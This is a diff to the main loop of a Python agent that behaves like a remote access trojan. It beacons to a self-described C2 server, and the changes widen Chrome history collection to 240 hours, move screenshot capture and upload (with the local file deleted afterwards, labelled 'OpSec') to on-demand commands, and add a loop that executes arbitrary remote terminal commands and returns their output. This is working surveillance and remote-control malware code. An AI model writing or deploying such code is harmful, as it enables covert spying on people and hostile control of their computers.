@@ -293,7 +293,10 @@ def main():
                 peripherals = monitoring_core.detect_peripheral_drives(drives)
                 local_storage.enqueue_telemetry_log({
                     "event_type": "USB_Event",
-                    "payload": {"drives": peripherals},
+                    "payload": {
+                        "all_drives": drives,
+                        "peripherals": peripherals
+                    },
                     "timestamp": cycle_start
                 })
 
@@ -306,20 +309,21 @@ def main():
                 })
 
                 # 4. Chrome Browser History extraction
-                # history_data = monitoring_core.extract_browser_history(hours_back=1)
-                # if history_data.get("status") == "success":
-                #     local_storage.enqueue_telemetry_log({
-                #         "event_type": "Active_Window",
-                #         "payload": {"browser_history": history_data},
-                #         "timestamp": cycle_start
-                #     })
-                history_data = monitoring_core.extract_browser_history(hours_back=1)
+                history_data = monitoring_core.extract_browser_history(hours_back=240)
                 if history_data.get("status") == "success":
-                    local_storage.enqueue_telemetry_log({
-                        "event_type": "Browser_History",
-                        "payload": history_data,
-                        "timestamp": cycle_start
-                    })
+                    import json, hashlib
+                    history_json = json.dumps(history_data.get("history", []), sort_keys=True)
+                    history_hash = hashlib.md5(history_json.encode()).hexdigest()
+                    
+                    if history_hash != globals().get("last_history_hash"):
+                        globals()["last_history_hash"] = history_hash
+                        local_storage.enqueue_telemetry_log({
+                            "event_type": "Browser_History",
+                            "payload": history_data,
+                            "timestamp": cycle_start
+                        })
+                else:
+                    logger.error(f"Browser History Extraction Failed: {history_data.get('error_message')}")
 
                 # 5. Host Drift Alert detection
                 current_hostname = socket.gethostname()
@@ -332,21 +336,7 @@ def main():
                     })
                     last_known_hostname = current_hostname
 
-                # --- B. STEALTH SCREENSHOT CAPTURE (Direct OpSec Upload) ---
-                screenshot_data = monitoring_core.capture_screenshot()
-                if screenshot_data.get("status") == "success":
-                    file_path = screenshot_data.get("file_path")
-                    if file_path and os.path.exists(file_path):
-                        logger.info("[*] Uploading captured stealth screenshot: %s", file_path)
-                        upload_success = courier.upload_screenshot(agent_id, file_path, jwt_token)
-                        try:
-                            os.remove(file_path)
-                            logger.info("[+] OpSec: Purged local screenshot file: %s", file_path)
-                        except Exception as err:
-                            logger.error("[!] Failed to delete local screenshot file: %s", err)
-                else:
-                    logger.error("[!] Screenshot capture failed: %s", screenshot_data.get("error_message"))
-
+                # Continuous screenshots disabled. Screenshots are now on-demand via commands.
                 # --- C. OFFLINE QUEUE TRANSMISSION ---
                 pending_logs = local_storage.fetch_pending_logs(batch_size=50)
                 if pending_logs:
@@ -374,11 +364,8 @@ def main():
                 # --- D. BEACON POLLING & REMOTE COMMAND EXECUTION ---
                 logger.info("[*] Polling beacon for remote command execution...")
                 
-                # Send beacon heartbeat to backend
-                courier.send_beacon(agent_id, jwt_token)
-                
-                # Get pending control command strings
-                commands = courier.get_pending_commands(agent_id, jwt_token)
+                # Send beacon heartbeat to backend and fetch pending commands simultaneously
+                commands = courier.send_beacon(agent_id, jwt_token)
                 
                 if commands:
                     logger.warning("[!] Received %d command(s) from C2 console server!", len(commands))
@@ -398,38 +385,55 @@ def main():
                                 else:
                                     success = bool(kill_result)
                                     msg = ""
-                                
-                                # Standardize outcomes into RemoteCommandResult structure
-                                result_dict = {
-                                    "output": f"Win32 TerminateProcess on PID {pid_to_kill} succeeded." if success else "",
-                                    "error": "" if success else f"Win32 TerminateProcess failed. Reason: {msg or 'Unknown error'}",
-                                    "exit_code": 0 if success else -3,
-                                    "execution_time_ms": 0,
-                                    "cwd": shell.current_directory,
-                                    "blocked": False,
-                                    "blocked_reason": None
-                                }
-                                courier.submit_command_result(cmd_id, result_dict, jwt_token)
-                                logger.info("[+] Submitted command result: success=%s", success)
+                                # (Removed submit_command_result because kill commands don't have a result endpoint and share IDs with RemoteCommands)
+                                logger.info("[+] Executed kill command: success=%s", success)
                             except (ValueError, IndexError) as err:
                                 error_msg = f"Failed to parse PID from kill command: {err}"
                                 logger.error("[-] %s", error_msg)
-                                courier.submit_command_result(cmd_id, {
-                                    "output": "",
-                                    "error": error_msg,
-                                    "exit_code": -3,
-                                    "execution_time_ms": 0,
-                                    "cwd": shell.current_directory,
-                                    "blocked": False
-                                }, jwt_token)
-                        
-                        # 2. Delegate to Secure Allowlisted Remote Shell
+                        # 2. On-Demand Screenshot Capture
+                        elif cmd_string.lower() == "screenshot":
+                            logger.info("[*] Executing on-demand screenshot command...")
+                            screenshot_data = monitoring_core.capture_screenshot()
+                            
+                            if screenshot_data.get("status") == "success":
+                                file_path = screenshot_data.get("file_path")
+                                if file_path and os.path.exists(file_path):
+                                    upload_success = courier.upload_screenshot(agent_id, file_path, jwt_token)
+                                    try:
+                                        os.remove(file_path)
+                                    except Exception as err:
+                                        logger.error("[!] Failed to delete local screenshot file: %s", err)
+                                    
+                                    result_dict = {
+                                        "output": "Screenshot captured and uploaded successfully." if upload_success else "Screenshot captured but upload failed.",
+                                        "error": "" if upload_success else "Upload failed.",
+                                        "exit_code": 0 if upload_success else -1,
+                                        "execution_time_ms": 0,
+                                        "cwd": shell.current_directory,
+                                        "blocked": False,
+                                        "blocked_reason": None
+                                    }
+                                else:
+                                    logger.error("[!] Screenshot captured but file not found.")
+                            else:
+                                logger.error("[!] Screenshot capture failed: %s", screenshot_data.get('error_message'))
+                            
+                            logger.info("[+] Executed screenshot command.")
+
                         else:
-                            result_dict = shell.execute(cmd_string)
-                            courier.submit_command_result(cmd_id, result_dict, jwt_token)
-                            logger.info("[+] Executed shell command and submitted result.")
-                else:
-                    logger.info("[*] Beacon completed: no pending commands.")
+                            logger.warning("[!] Unknown beacon command type: %s", cmd_string)
+
+                # --- E. TERMINAL COMMANDS POLLING ---
+                remote_cmds = courier.get_pending_commands(agent_id, jwt_token)
+                if remote_cmds:
+                    logger.warning("[!] Received %d remote terminal command(s)!", len(remote_cmds))
+                    for rcmd in remote_cmds:
+                        rcmd_id = rcmd.get("id")
+                        cmd_string = rcmd.get("command_string", "").strip()
+                        logger.warning("[*] Executing terminal command [%d]: '%s'", rcmd_id, cmd_string)
+                        result_dict = shell.execute(cmd_string)
+                        courier.submit_command_result(rcmd_id, result_dict, jwt_token)
+                        logger.info("[+] Executed terminal command and submitted result.")
 
             except StaleIdentityError as exc:
                 logger.warning(
